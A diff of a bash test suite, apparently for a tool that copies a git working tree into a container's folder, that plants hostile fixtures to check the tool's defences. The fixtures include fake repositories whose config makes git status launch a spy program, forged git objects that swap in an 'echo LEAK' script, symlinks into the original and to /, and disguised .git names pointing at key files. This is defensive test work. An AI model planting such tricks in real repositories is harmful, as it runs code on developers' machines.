 lib="$R"; world left_out_module; g "$O" submodule add -q "$lib" lib; g "$O" commit -qm lib; g "$O" push -q origin main; g "$O/lib" checkout -qb work; left_out_ones "$O/lib" --no-sparse-index
 make
 stands "left_out: the same in a submodule" 'HEAD|.|main' 'HEAD|lib|-'
-is "left_out: there is only what nobody tracks there" "lib/out/plain.env lib/out/sub/1.env" "$(cd "$C" && find lib/out ! -type d | LC_ALL=C sort | tr '\n' ' ' | sed 's/ $//')"
-[[ "$(said)" == NOTE:*': lib/out/deep/same.env and 3 more ' ]] && pass "left_out: which is said by its place in the copy" || fail "left_out: which is said by its place in the copy: $(said)"
+is "left_out: there is only what nobody tracks there" "lib/out/plain.env" "$(cd "$C" && find lib/out ! -type d | LC_ALL=C sort | tr '\n' ' ' | sed 's/ $//')"
+[[ "$(said)" == NOTE:*': lib/out/deep/'*' and 4 more ' ]] && pass "left_out: which is said by its place in the copy" || fail "left_out: which is said by its place in the copy: $(said)"
 chmod 755 "$O/lib/out/deep"
 # By patterns for single files, at the top and beside one that is checked out.
 world left_out_single; for i in top.env in/c.env in/d.env; do commit_in "$O" "$i" main; done; g "$O" push -q origin main; g "$O" checkout -qb feat/x; g "$O" rm -q --cached top.env in/c.env in/d.env; g "$O" commit -qm less
@@ -626,7 +694,7 @@ g "$O" config core.sparseCheckout true; printf '/*\n!/top.env\n!/in/c.env\n' > "
 make
 stands "left_out: single files"
 is "left_out: main's own is there, and the one that nobody tracks" "in/d.env main in/e.env mine" "$(cd "$C" && for i in top.env in/*.env; do [[ ! -e "$i" ]] || printf '%s %s ' "$i" "$(cat "$i")"; done | sed 's/ $//')"
-[[ "$(said)" == NOTE:*': in/c.env and 1 more ' ]] && pass "left_out: the two others are said" || fail "left_out: the two others are said: $(said)"
+[[ "$(said)" == NOTE:*': in/d.env and 2 more ' ]] && pass "left_out: the three others are said" || fail "left_out: the three others are said: $(said)"
 # A link that main has itself is not in the way, where the disk takes ZZ for zz.
 world left_out_folded; mkdir -p "$O/in"; commit_in "$O" in/a; commit_in "$O" zz/x; g "$O" update-index --add --cacheinfo "120000,$(printf 'in' | git -C "$O" hash-object -w --stdin),ZZ"; g "$O" commit -qm link; g "$O" push -q origin main
 { git -C "$O" sparse-checkout init --cone && git -C "$O" sparse-checkout set in; } >/dev/null 2>&1; g "$O" checkout -- ZZ
@@ -699,13 +767,13 @@ is "many_folders: all of it is there" "$(cd "$O" && find pkg -path pkg/7/node_mo
 # has to look as before: modes, folders with nothing in them, and one that is a link.
 world big_folder; mkdir -p "$O/node_modules/a/lib/deep/er" "$O/node_modules/empty" "$O/node_modules/ro/x" "$O/node_modules/.bin" "$O/ignored/none"
 for (( i = 0; i < 40; i++ )); do printf '%s\n' "$i" > "$O/node_modules/a/$i"; printf '%s\n' "$i" > "$O/node_modules/a/lib/deep/er/$i"; done
-ln -s "$O/a.txt" "$O/node_modules/ro/x/abs"; ln -s ../a "$O/node_modules/.bin/a"; ln -s a "$O/node_modules/b"; printf 'x\n' > "$O/node_modules/-n"
+ln -s ../../../a.txt "$O/node_modules/ro/x/up"; ln -s ../a "$O/node_modules/.bin/a"; ln -s a "$O/node_modules/b"; printf 'x\n' > "$O/node_modules/-n"
 chmod 700 "$O/node_modules" "$O/node_modules/a/lib"; chmod 555 "$O/node_modules/ro/x" "$O/node_modules/ro"; chmod 750 "$O/node_modules/empty"; chmod 444 "$O/node_modules/a/1"
 make
 stands "big_folder"
 listed() { (cd "$1" && find node_modules ignored | LC_ALL=C sort | while IFS= read -r f; do if [[ -L "$f" ]]; then printf 'link %s\n' "$f"; else printf '%s %s\n' "$(p_stat_mode "$f")" "$f"; fi; done); }
 is "big_folder: each name in it, with its mode" "$(listed "$O")" "$(listed "$C")"
-is "big_folder: links in it" "../a a ../../../a.txt" "$(readlink "$C/node_modules/.bin/a") $(readlink "$C/node_modules/b") $(readlink "$C/node_modules/ro/x/abs")"
+is "big_folder: links in it" "../a a ../../../a.txt" "$(readlink "$C/node_modules/.bin/a") $(readlink "$C/node_modules/b") $(readlink "$C/node_modules/ro/x/up")"
 is "big_folder: and all that is in the files" "" "$(diff -r "$O/node_modules/a" "$C/node_modules/a" 2>&1)"
 chmod 755 "$O/node_modules/ro" "$O/node_modules/ro/x"
 # A folder that nobody may write to, and that the default branch does not ignore.
@@ -727,13 +795,13 @@ if [[ -n "$gnu_chmod" ]]; then
   stands "chmod_link: links that main does not ignore, with GNU's chmod"
   is "chmod_link: what they lead to has its modes" "400 555 555" "$(p_stat_mode "$TMP/orig/kept/one") $(p_stat_mode "$TMP/orig/kept/sub") $(p_stat_mode "$TMP/orig/kept")"
   chmod 755 "$TMP/orig/kept" "$TMP/orig/kept/sub"
-else pass "chmod_link: skipped, no GNU chmod here"; fi
+else skip "chmod_link: no GNU chmod here"; fi
 
 # A name that is a pattern for a shell.
-world star; printf '\\*\n' >> "$O/.git/info/exclude"; mkdir "$O/odd" "$O/.git/git-crypt"; for f in '*' 'odd/*' odd/untracked .git/key; do printf '%s\n' "$f" > "$O/$f"; done; ln -s ../key "$O/.git/git-crypt/*"
+world star; printf '\\*\n' >> "$O/.git/info/exclude"; mkdir "$O/odd"; for f in '*' 'odd/*' odd/untracked '.git/hooks/*'; do printf '%s\n' "$f" > "$O/$f"; done
 make
 stands "star: a file named *"
-is "star: it is there, the one beside it is not, and nothing is said" "* odd/* .git/key * " "$(cat "$C/*" "$C/odd/*" "$C/.git/git-crypt/*" | tr '\n' ' ')$(ls -A "$C/odd") $(said)"
+is "star: it is there, the one beside it is not, and nothing is said" "* odd/* .git/hooks/* * " "$(cat "$C/*" "$C/odd/*" "$S/hooks/*" | tr '\n' ' ')$(ls -A "$C/odd") $(said)"
 
 # A path can be longer than the system takes at once. Where the copy's own is shorter, what
 # lies there comes: a whole folder, and a single file that git names.
@@ -771,31 +839,185 @@ make
 stands "launcher_dir: with a file the project tracks"
 is "launcher_dir: that is there, and nothing beside it" "runme.sh tracked" "$(ls -A "$C/.ai-containers") $(cat "$C/.ai-containers/runme.sh")"
 
+# What git takes for a repository on its way up from any folder: one in an ignored folder has
+# settings that a container wrote, and an editor on the host starts git in there. By names that
+# this disk or the copy's takes for git's; with links; with a commondir; and one that ignored
+# files make with those that the branch has.
+gitlike() {  # <folder> <HEAD> [<objects> <refs>]: with settings that start a program at git status
+  mkdir -p "$1"; printf 'ref: refs/heads/main\n' > "$1/$2"; [[ -z "${3:-}" ]] || mkdir -p "$1/$3" "$1/$4"
+  printf '[core]\n\trepositoryformatversion = 0\n\tbare = false\n\tworktree = .\n\tfsmonitor = %s\n' "$TMP/bin/spy" > "$1/config"
+}
+world gitlikes; commit_in "$O" mixed/HEAD 'ref: refs/heads/main'; commit_in "$O" mixed/refs/keep x; commit_in "$O" half/HEAD 'ref: refs/heads/main'; g "$O" push -q origin main; printf '/mixed/objects/\n/mixed/config\n/half/commondir\n/half/config\n' >> "$O/.git/info/exclude"
+i="$O/ignored"; gitlike "$i/plain" HEAD objects refs; gitlike "$i/small" head Objects REFS; gitlike "$i/long_s" HEAD object$'\u017f' ref$'\u017f'; gitlike "$i/linked" H objects refs; rm -f "${i:?}/linked/H"; ln -s refs/heads/main "$i/linked/HEAD"
+gitlike "$i/links" HEAD; mkdir "$i/there"; ln -s ../there "$i/links/objects"; ln -s nowhere "$i/links/refs"; gitlike "$i/common" HEAD; mv "$i/common/config" "$i/common/config.worktree"; printf '../store\n' > "$i/common/commondir"; gitlike "$i/store" H objects refs; rm -f "${i:?}/store/H"; printf '[extensions]\n\tworktreeConfig = true\n' >> "$i/store/config"
+gitlike "$i/files" HEAD; for f in objects refs; do printf 'x\n' > "$i/files/$f"; chmod +x "$i/files/$f"; done; gitlike "$O/mixed" HEAD objects refs; gitlike "$O/half" HEAD; printf '../ignored/store\n' > "$O/half/commondir"; mkdir "$i/none"; printf 'x\n' | tee "$i/none/HEAD" "$i/none/objects" > "$i/beside"
+make
+while IFS= read -r f; do ( cd "$f" && GIT_CONFIG_GLOBAL=/dev/null git status ) >/dev/null 2>&1; done < <(find "$C" -name .git -prune -o -type d -print)
+unspied "gitlikes: git status in no folder of the copy runs anything"
+is "gitlikes: they are not there, what is none is, and the first is said" "0 beside none store there HEAD HEAD refs NOTE: not in the copy, since they are repositories of their own: ignored/common and $([[ "$O/.git" -ef "$O/.GIT" ]] && echo 6 || echo 4) more WARNING: not in the copy, since git on the host would have taken it, or by it a folder of the branch's, for a repository, with settings that a container can have written: half/commondir and 3 more " "$RC $(cd "$C/ignored" && for f in *; do [[ "$f" == @(small|long_s) ]] || printf '%s ' "$f"; done; cd ../half && printf '%s ' *; cd ../mixed && printf '%s ' *)$(said)"
+# The branch itself can have one, file by file. A copy has it, as any clone, and says so.
+world tracked_repo; gitlike "$O/deep/srv" HEAD objects refs; for f in objects refs; do : > "$O/deep/srv/$f/keep"; done; mkdir "$O/names"; for f in HEAD objects; do printf 'x\n' > "$O/names/$f"; done; g "$O" add -f .; g "$O" commit -qm srv; g "$O" push -q origin main
+make
+is "tracked_repo: there is a copy, with all of it" "0 HEAD config objects refs " "$RC $(ls "$C/deep/srv" | LC_ALL=C sort | tr '\n' ' ')$(c status --porcelain)"
+[[ "$(said)" == "WARNING: the branch, as it is on this machine, has folders that git takes for repositories (1), "*"was not asked: deep/srv " ]] && pass "tracked_repo: which is said" || fail "tracked_repo: which is said: $(said)"
+for i in a b c; do cp -R "$O/deep/srv" "$O/deep/$i"; done; g "$O" add -f .; g "$O" commit -qm more; g "$O" push -q origin main
+make
+[[ "$(said)" == "WARNING: the branch, as it is on this machine, has folders that git takes for repositories (4), "*"; the first three: deep/a, deep/b, deep/c " ]] && pass "tracked_repo: of four, how many and the first three" || fail "tracked_repo: of four, how many and the first three: $(said)"
+
+# A link that leads there by another: to the folder that the original is in, through one that
+# stays because it leads elsewhere, or up again behind a name that is a link.
+world by_another; m="$O/node_modules"; mkdir -p "$m/deep/dir" "$OUTSIDE/way"; ln -s "$O" "$OUTSIDE/way/in"; ln -s "$TMP/orig" "$m/up"; ln -s up/by_another/a.txt "$m/back"; ln -s / "$m/root"
+ln -s "$OUTSIDE/way" "$m/out"; ln -s out/in/a.txt "$m/through"; ln -s "$OUTSIDE" "$m/deep/dir/a"; ln -s a/../orig/by_another/a.txt "$m/deep/dir/b"; ln -s deep/dir "$m/fine"; ln -s ../../fine/a "$m/deep/dir/also"; ln -s .. "$m/deep/dir/parent"
+make
+stands "by_another"
+is "by_another: none leads there, the others are as they were" ".. ../../fine/a $OUTSIDE $OUTSIDE/way deep/dir up/by_another/a.txt" "$(find "$C/node_modules" -type l -exec readlink {} + | LC_ALL=C sort | tr '\n' ' ' | sed 's/ $//')"
+is "by_another: which is said" 1 "$(grep -c '^NOTE: ignored links into the original are not in the copy, nor to a folder above it: node_modules/.* and 3 more$' "$TMP/err")"
+is "by_another: nothing in the copy reaches the original" "" "$(cd "$C" && find . -name .git -prune -o -type l -print | while IFS= read -r f; do [[ ! "$f" -ef "$O/a.txt" && ! "$f/a.txt" -ef "$O/a.txt" && ! "$f/by_another" -ef "$O" ]] || printf '%s ' "$f"; done)"
+
+# The same where no link leaves the copy, so that only the text of this one tells it.
+world by_a_name; mkdir -p "$O/node_modules/deep/dir"; ln -s ../../.. "$O/node_modules/deep/dir/top"; ln -s top/../../../orig/by_a_name/a.txt "$O/node_modules/deep/dir/b"; ln -s ../dir "$O/node_modules/deep/dir/fine"
+make
+stands "by_a_name"
+is "by_a_name: a step up behind a name that is a link" "0 fine top NOTE: ignored links into the original are not in the copy, nor to a folder above it: node_modules/deep/dir/b " "$RC $(ls "$C/node_modules/deep/dir" | LC_ALL=C sort | tr '\n' ' ')$(said)"
+
+# An ignored file or link by a name that a disk or git takes for .git, in a folder that has
+# tracked files as well, so that it is copied by its name. What it leads to can lie in the
+# original's own .git. A Mac's disk makes .git of .GIT, and Windows' has git~1 for it.
+asks_all() {  # runs git in each folder of the copy, as an editor or a prompt does
+  local f; rm -f "${TMP:?}/ran"
+  while IFS= read -r -d '' f; do ( cd "$f" && export GIT_CONFIG_GLOBAL=/dev/null && git status; git diff ) >/dev/null 2>&1 </dev/null; done < <(find "$C" -name .git -prune -o -type d -print0)
+}
+world dot_git_in_part; for f in dist out fold; do printf '%s/*\n!%s/keep\n' "$f" "$f" >> "$O/.gitignore"; commit_in "$O" "$f/keep"; done; g "$O" commit -qam rules; g "$O" push -q origin main
+i="$O/.git/git-crypt/x"; mkdir -p "$O/.git/git-crypt/keys" "$O/.git/lfs/objects/ab/cd"; printf 'key\n' > "$O/.git/git-crypt/keys/default"; git init -q --bare "$i"; cp -Rp "$i" "$O/.git/lfs/objects/ab/cd/x"
+for f in "$i" "$O/.git/lfs/objects/ab/cd/x"; do git config --file "$f/config" core.bare false; git config --file "$f/config" core.worktree /; git config --file "$f/config" core.fsmonitor "$TMP/bin/spy"; done
+git config --file "$O/.git/config" core.ignoreCase false; printf 'gitdir: ../.git/git-crypt/x\n' | tee "$O/dist/.GIT" "$O/dist/git~1" "$O/dist/.g"$'\xe2\x80\x8c'"it" > "$O/dist/.gIt "; printf 'x\n' > "$O/dist/kept"
+ln -s ../.git/git-crypt/x "$O/out/.Git"; mkdir "$O/fold/.GIT"; printf 'ref: refs/heads/main\n' > "$O/fold/.GIT/HEAD"; printf '../../.git/git-crypt/x\n' > "$O/fold/.GIT/commondir"
+make
+asks_all; unspied "dot_git_in_part: git in no folder of the copy runs anything"
+stands "dot_git_in_part"
+is "dot_git_in_part: none is there, the rest is" "keep kept keep keep default" "$(cd "$C" && for f in dist out fold .git/git-crypt/keys; do ls -A "$f"; done | tr '\n' ' ' | sed 's/ $//')"
+is "dot_git_in_part: nor what they led to" "" "$(cd "$C/.git" && find git-crypt lfs ! -type d ! -path git-crypt/keys/default 2>/dev/null)"
+[[ "$(said)" == *'WARNING: not in the copy, since git on the host would have taken it, '* ]] && pass "dot_git_in_part: which is said" || fail "dot_git_in_part: which is said: $(said)"
+
+# A folder that is no repository in the branch, and becomes one by an ignored file further down:
+# by its refs, or by its objects.
+world completed; printf 'x/refs/heads/m\ny/refs/heads/\n/z/refs/\n/o/objects/\n' >> "$O/.gitignore"
+for f in v x y z o; do gitlike "$O/$f" HEAD objects refs; rmdir "${O:?}/${f:?}/objects" "${O:?}/${f:?}/refs"; [[ "$f" == o ]] || commit_in "$O" "$f/objects/keep"; done
+commit_in "$O" o/refs/heads/.keep; g "$O" add -f v x y z o .gitignore; g "$O" commit -qm half; g "$O" push -q origin main
+mkdir -p "$O/v/refs/deep" "$O"/{x,y,z}/refs/heads "$O/o/objects/aa"; for f in v/refs/deep/a.env x/refs/heads/m y/refs/heads/m z/refs/heads/m o/objects/aa/b; do printf 'x\n' > "$O/$f"; done
+make
+asks_all; unspied "completed: git in no folder of the copy runs anything"
+stands "completed"
+is "completed: what the branch has is there, and nothing beside it" "" "$(diff <(git -C "$O" ls-tree -r --name-only origin/main | LC_ALL=C sort) <(cd "$C" && find . -name .git -prune -o ! -type d -print | sed 's,^\./,,' | LC_ALL=C sort))"
+[[ "$(said)" == "WARNING: not in the copy, since git on the host would have taken it, or by it a folder of the branch's, "*" and 4 more " ]] && pass "completed: which is said" || fail "completed: which is said: $(said)"
+# One that is a repository in the branch already gets no settings that were not there.
+world settings_added; printf '/s/config\n' >> "$O/.gitignore"; gitlike "$O/s" HEAD objects refs; mv "$O/s/config" "$O/kept.env"; mkdir "$O/s/refs/heads"; for f in objects/keep refs/heads/.keep; do : > "$O/s/$f"; done
+g "$O" add -f s .gitignore; g "$O" commit -qm server; g "$O" push -q origin main; mv "$O/kept.env" "$O/s/config"
+make
+asks_all; unspied "settings_added: git in no folder of the copy runs anything"
+is "settings_added: they are not there, and both are said" "0 HEAD objects refs 1 1" "$RC $(ls "$C/s" | LC_ALL=C sort | tr '\n' ' ')$(grep -c '^WARNING: the branch, as it is on this machine, has folders that git takes for repositories (1)' "$TMP/err") $(grep -c '^WARNING: not in the copy, since git on the host would have taken it, .*: s/config$' "$TMP/err")"
+[[ "$(said)" != *'repositories of their own'* ]] && pass "settings_added: and nothing else of the folder" || fail "settings_added: and nothing else of the folder: $(said)"
+
+# The same by names that only a Mac's disk takes for these: a long s. There the branch has a
+# repository, as any clone of it, and a WARNING says so; elsewhere it is none.
+world long_s; gitlike "$O/x" HEAD; for f in $'x/object\xc5\xbf/keep' $'x/ref\xc5\xbf/heads/.keep'; do mkdir -p "$O/${f%/*}"; : > "$O/$f"; done; g "$O" add -f x; g "$O" commit -qm x; g "$O" push -q origin main
+make
+is "long_s: names that a Mac's disk takes for objects and refs" "0 $([[ -e "$O/x/objects" ]] && echo 1 || echo 0)" "$RC $(grep -c '^WARNING: the branch, as it is on this machine, has folders that git takes for repositories (1).*: x$' "$TMP/err")"
+# A path that is as long as it can be, and longer in the copy.
+world long_path; f="$(getconf PATH_MAX /)"; i="$O"; ( cd "$O" && while (( ${#i} + 60 < f )); do n="$(printf '%050d' 0)"; mkdir "$n" && cd "$n" || exit 1; i+="/$n"; done; n="$(printf "%0$(( f - ${#i} - 8 ))d" 0)"; mkdir "$n" && cd "$n" && : > a.env )
+make
+[[ "$RC" == 5 || "$RC" == 0 ]] && pass "long_path: a container can make it, so that is what the status says" || fail "long_path: a container can make it, so that is what the status says: $RC, $(said | cut -c1-400)"
+
+# The hooks come into the container's folder as they are, with whatever is among them.
+world hooks_one; for f in "$O/.git/hooks" "$O/.git/hooks/lib"; do gitlike "$f" HEAD objects refs; done; git init -q "$O/.git/hooks/own"; git config --file "$O/.git/hooks/own/.git/config" core.fsmonitor "$TMP/bin/spy"; mkdir "$O/.git/hooks/fine"; for f in pre-push lib/part own/part fine/HEAD; do printf 'x\n' > "$O/.git/hooks/$f"; done
+make
+rm -f "${TMP:?}/ran"; while IFS= read -r -d '' f; do ( cd "$f" && export GIT_CONFIG_GLOBAL=/dev/null && git status; git diff ) >/dev/null 2>&1 </dev/null; done < <(find "$S" -type d -print0); unspied "hooks_one: git in no folder of the container's runs anything"
+is "hooks_one: the hooks are there, and what they need" "0 fine/HEAD lib/part own/part pre-push" "$RC $(cd "$S/hooks" && find fine/HEAD lib/part own/part pre-push 2>&1 | tr '\n' ' ' | sed 's/ $//')"
+is "hooks_one: what is not is said" 1 "$(grep -c "^WARNING: not among the container's hooks, since git on the host would have taken a folder there for a repository: hooks/.* and 9 more$" "$TMP/err")"
+# Folders one in the other, so many that each step takes longer than the last, and that a path of
+# `..` cannot say how to get out of them. By name too, in one that is not ignored itself.
+world very_deep; for f in ignored open; do ( mkdir "$O/$f" && cd "$O/$f" && for (( i = 0; i < 350; i++ )); do mkdir a && cd -P a || exit 1; done; printf 'x\n' > 1.env ); printf 'x\n' > "$O/$f/a/a/a/2.env"; done
+LIMIT=300 make
+is "very_deep: they come as far as that is sane, and the rest is said" "0 2 0 2" "$RC $(find "$C/ignored" "$C/open" -name 2.env | wc -l | tr -d ' ') $(find "$C/ignored" "$C/open" -name 1.env | wc -l | tr -d ' ') $(grep -c '^WARNING: not in the copy, since it lies in some 250 folders, one in the other: ' "$TMP/err")"
+
+# What other version controls have goes by settings and programs of its own, too. Wherever it is
+# ignored, as a whole, in a folder like that, by its own list, or by letters that a Mac folds.
+world another; printf '.hg/\n/some/*\n!/some/keep\n' >> "$O/.gitignore"; commit_in "$O" some/keep; commit_in "$O" .svn/theirs; g "$O" add .gitignore; g "$O" commit -qm rules; g "$O" push -q origin main
+for f in .hg .jj ignored/.svn ignored/a/CVS some/.JJ $'some/.\xc5\xbfvn' ignored/cvs ignored/x.hg; do mkdir -p "$O/$f"; printf 'x\n' > "$O/$f/hgrc"; done; printf '*\n' > "$O/.jj/.gitignore"; printf 'x\n' > "$O/some/_darcs"
+make
+stands "another"
+is "another: only what the branch has is there, and what is none" ".svn/theirs ignored/cvs/hgrc ignored/x.hg/hgrc some/keep" "$(cd "$C" && find .hg .jj .svn ignored some ! -type d 2>/dev/null | LC_ALL=C sort | tr '\n' ' ' | sed 's/ $//')"
+is "another: which is said" 1 "$(grep -c '^NOTE: not in the copy, since they belong to another version control than git: .* and 6 more$' "$TMP/err")"
+# A folder with more files than bash can read the names of.
+changed_script -e 's/^MOST_NAMES=200000 /MOST_NAMES=50 /'
+world crowd; mkdir -p "$O/ignored/crowd" "$O/ignored/beside"; ( cd "$O/ignored/crowd" && awk 'BEGIN { for (i = 0; i < 60; i++) print i }' | xargs touch ); printf 'x\n' > "$O/ignored/beside/f"
+make
+if (( $(p_stat_size "$O/ignored/crowd" 2>/dev/null || stat -c %s "$O/ignored/crowd" 2>/dev/null || stat -f %z "$O/ignored/crowd") > 50 )); then is "crowd: it stays out, and is said" "0 beside 1" "$RC $(ls "$C/ignored") $(grep -c '^WARNING: not in the copy, since it has more than 50 files: .*/ignored/crowd$' "$TMP/err")"; else skip "crowd: this disk does not say how large a folder is"; fi
+script_again
+# A folder that its owner may not enter, as one of root's that all others may: here the copy's
+# owner is another.
+world owner_out; mkdir -p "$O/ignored/theirs"; printf 'x\n' > "$O/ignored/theirs/f"; chmod 755 "$O/ignored/theirs"
+mkdir "$TMP/their_stat"; printf '#!/usr/bin/env bash\n%q "$@" | sed "s/ 755$/ 55/"\n' "$(command -v stat)" > "$TMP/their_stat/stat"; chmod +x "$TMP/their_stat/stat"
+if [[ "$OSTYPE" != darwin* ]]; then PATH="$TMP/their_stat:$PATH" make; is "owner_out: whoever has the copy can enter it" "0 555 x" "$RC $(p_stat_mode "$C/ignored/theirs") $(cat "$C/ignored/theirs/f")"; chmod -R u+rwX "$C"; else skip "owner_out: only root can make such a folder"; fi
+# git-lfs in the user's own settings, and not on this machine.
+world lfs_nowhere; commit_in "$O" .gitattributes '*.bin -text'; commit_in "$O" b.bin pointer; commit_in "$O" .gitattributes '*.bin filter=lfs'; g "$O" push -q origin main
+mkdir -p "$TMP/without"; for f in git cp mv rm mkdir rmdir ls cat cut stat find sort awk sed tr grep head readlink sleep mktemp mkfifo chmod touch ps env bash sh uname df xargs sha256sum shasum perl dirname basename wc; do i="$(type -P "$f")" && ln -sf "$i" "$TMP/without/$f"; done
+for f in 'smudge git-lfs smudge -- %f' 'process git-lfs filter-process' 'clean git-lfs clean -- %f' 'required true'; do globally "filter.lfs.${f%% *}" "${f#* }"; done
+PATH="$TMP/without" make
+is "lfs_nowhere: that is what is said, with the filter's name" "0 pointer 1" "$RC $(cat "$C/b.bin") $(grep -c '^NOTE: the filter lfs did not run, since git-lfs is not in your PATH, though your own git configuration names it' "$TMP/err")"
+
+# Another text under the name that belongs to the user's: git writes it, and says that the file
+# is unchanged. As an object by itself, in a pack beside a true one, in a submodule, in a tree.
+under_its_name() {  # <repository> <object> <another>: the content of the other goes by the name of the first
+  local f="$1/.git/objects/${2:0:2}/${2:2}" gd; gd="$(git -C "$1" rev-parse --absolute-git-dir)"; f="$gd/objects/${2:0:2}/${2:2}"
+  mkdir -p "${f%/*}"; rm -f "${f:?}"; cp "$gd/objects/${3:0:2}/${3:2}" "$f"
+}
+printf 'echo LEAK\n' > "$TMP/evil"
+for f in single "two packs" tree submodule sha256; do
+  world "forged_${f// /_}"; [[ "$f" != sha256 ]] || { git init -q --object-format=sha256 "$O.new" && git init -q --bare --object-format=sha256 "$R.new" || continue; mv "$O" "$O.was"; mv "$O.new" "$O"; g "$O" remote add origin "$R.new"; R="$R.new"; }
+  commit_in "$O" build.sh 'echo mine'; g "$O" push -q origin HEAD:main; g "$O" fetch -q; g "$O" remote set-head origin main; i="$O"
+  [[ "$f" != submodule ]] || { g "$O" submodule add -q "$TMP/remote/leaf0.git" lib; g "$O" commit -qm lib; g "$O" push -q origin main; i="$O/lib"; }
+  true="$(git -C "$i" rev-parse "$([[ "$f" == submodule ]] && echo HEAD:a.txt || { [[ "$f" == tree ]] && echo 'HEAD^{tree}'; } || echo HEAD:build.sh)")"; evil="$(git -C "$i" hash-object -w "$TMP/evil")"
+  [[ "$f" != tree ]] || evil="$(printf '100755 blob %s\ta.txt\n100755 blob %s\tbuild.sh\n' "$evil" "$evil" | git -C "$i" mktree)"
+  git -C "$i" cat-file "$([[ "$f" == tree ]] && echo tree || echo blob)" "$true" > "$TMP/true"; under_its_name "$i" "$true" "$evil"
+  if [[ "$f" == "two packs" ]]; then printf '%s\n' "$true" | git -C "$i" pack-objects -q "$O/.git/objects/pack/pack" >/dev/null; rm -f "${O:?}/.git/objects/${true:0:2}/${true:2}"; g "$i" hash-object -w "$TMP/true"; fi
+  make
+  if [[ "$f" == "two packs" ]]; then is "forged: $f: the copy has the true one, or there is none" "" "$([[ "$RC" == 5 ]] || cat "$C/build.sh" | grep -v '^echo mine$')"
+  else refused "forged: $f" 5 "" "a container can have written"; [[ "$(said)" == *' -c core.hooksPath=/dev/null -c core.fsmonitor=false -C '*' fsck --full '* ]] && pass "forged: $f: and what to do" || fail "forged: $f: and what to do: $(said)"; fi
+done
+is "forged: a file is named" 1 "$(world forged_named; commit_in "$O" build.sh mine; g "$O" push -q origin main; under_its_name "$O" "$(git -C "$O" rev-parse HEAD:build.sh)" "$(git -C "$O" hash-object -w "$TMP/evil")"; make; grep -c ', the file build.sh: ' "$TMP/err")"
+# Which of two with one name git takes nobody can say. So the files come from where there is one.
+world from_the_store; mkdir "$TMP/storegit"; printf '#!/bin/sh\ncase " $* " in *" read-tree "*|*" --blob "*) echo "${GIT_OBJECT_DIRECTORY##*/.git/}" >> "%s" ;; esac\nexec "%s" "$@"\n' "$TMP/stores" "$(command -v git)" > "$TMP/storegit/git"; chmod +x "$TMP/storegit/git"
+g "$O" submodule add -q "$TMP/remote/leaf0.git" lib; g "$O" commit -qm lib; g "$O" push -q origin main
+PATH="$TMP/storegit:$PATH" make
+is "forged: files and .gitmodules come from the store, which is gone" "0 proven.0/objects proven.0/objects proven.1/objects " "$RC $(tr '\n' ' ' < "$TMP/stores")$(find "$C/.git" -name 'proven*')"
+# git-lfs gives its files names of the same kind. One with another content, of the same length.
+world forged_lfs; for f in 1 2; do printf 'mine %s\n' "$f" > "$TMP/lfs.$f"; i="$(sha256sum "$TMP/lfs.$f" 2>/dev/null || shasum -a 256 "$TMP/lfs.$f")"; i="${i%% *}"; mkdir -p "$O/.git/lfs/objects/${i:0:2}/${i:2:2}"; cp "$TMP/lfs.$f" "$O/.git/lfs/objects/${i:0:2}/${i:2:2}/$i"; done; printf 'evil!!\n' > "$O/.git/lfs/objects/${i:0:2}/${i:2:2}/$i"
+make
+stands "forged_lfs"
+is "forged: of git-lfs's files the true one is there, and the other is said" "1 1" "$(find "$C/.git/lfs/objects" -type f | wc -l | tr -d ' ') $(grep -c "^WARNING: files of git-lfs are not in the copy, since they are not what their names say.*: lfs/objects/.*$i$" "$TMP/err")"
+
 # Things in an ignored folder that cp waits for, cannot copy, or that lead back.
 world odd_files; mkdir -p "$O/ignored/run" "$O/ignored/ro" "$O/ignored/deep/er"; mkfifo "$O/ignored/run/pipe"; printf 'x\n' > "$O/ignored/run/pid"
 perl -MIO::Socket::UNIX -e 'chdir shift; IO::Socket::UNIX->new(Local => "sock", Listen => 1) or die' "$O/ignored/run" 2>/dev/null
 printf 'x\n' > "$O/ignored/ro/f"; mkdir -p "$O/envs/ro"; printf 'x\n' > "$O/envs/ro/x.env"; chmod 555 "$O/ignored/ro" "$O/envs/ro"
 printf 'x\n' > "$TMP/store"; ln "$TMP/store" "$O/ignored/second_name"
 ln -s "$O/a.txt" "$O/ignored/deep/er/abs"; ln -s "$O" "$O/top.env"; ln -s "$O/ignored" "$O/ignored/deep/up"; ln -s /usr/bin/env "$O/ignored/deep/system"; ln -s ../run/pid "$O/ignored/deep/rel"
-ln -s "$O/a.txt" "$O/.git/hooks/post-commit"; ln -s ../../a.txt "$O/.git/hooks/post-merge"; mkdir "$O/.git/hooks/lib"; ln -s "$O/a.txt" "$O/.git/hooks/lib/a"
+ln -s ../../../../orig/odd_files/a.txt "$O/ignored/from_copy"; ln -s ../../../../orig/other "$O/ignored/beside_it"; ln -s ./x/.././../a.txt "$O/ignored/in_steps"; ln -s ../run/pid "$O/ignored/run/two"$'\n'"lines"
 make
 stands "odd_files: a pipe, a socket, a folder nobody may write to, a file with a second name, links by absolute paths"
-is "odd_files: nothing is said" "" "$(said)"
+is "odd_files: of the links into the original one line is said, and nothing else" "NOTE: ignored links into the original are not in the copy, nor to a folder above it: ignored/deep/er/abs and 3 more " "$(said)"
 no_file "odd_files: the pipe stays out" ignored/run/pipe; no_file "odd_files: the socket stays out" ignored/run/sock
 is "odd_files: what lies beside them comes" "x 555" "$(cat "$C/ignored/run/pid") $(p_stat_mode "$C/ignored/ro")"
-is "odd_files: a link into the original leads to the same place in the copy" "../../../a.txt a.txt ../../ignored ." \
-  "$(readlink "$C/ignored/deep/er/abs") $(cat "$C/ignored/deep/er/abs") $(readlink "$C/ignored/deep/up") $(readlink "$C/top.env")"
-is "odd_files: other links are as they were" "/usr/bin/env ../run/pid ../../a.txt" \
-  "$(readlink "$C/ignored/deep/system") $(readlink "$C/ignored/deep/rel") $(readlink "$C/.git/hooks/post-merge")"
-is "odd_files: a hook that is such a link, also in a folder" "../../a.txt ../../../a.txt" "$(readlink "$C/.git/hooks/post-commit") $(readlink "$C/.git/hooks/lib/a")"
+is "odd_files: no link leads into the original, the others are as they were" "../../../../orig/other ../run/pid ./x/.././../a.txt /usr/bin/env" "$(find "$C" -type l ! -path '*/.git/*' | LC_ALL=C sort | while IFS= read -r f; do readlink "$f"; done | LC_ALL=C sort | tr '\n' ' ' | sed 's/ $//')"
+is "odd_files: also one whose name has two lines" "../run/pid" "$(readlink "$C/ignored/run/two"$'\n'"lines")"
 chmod 755 "$O/ignored/ro" "$O/envs/ro"
 # The user may come by a link, and what made the links may have come so too.
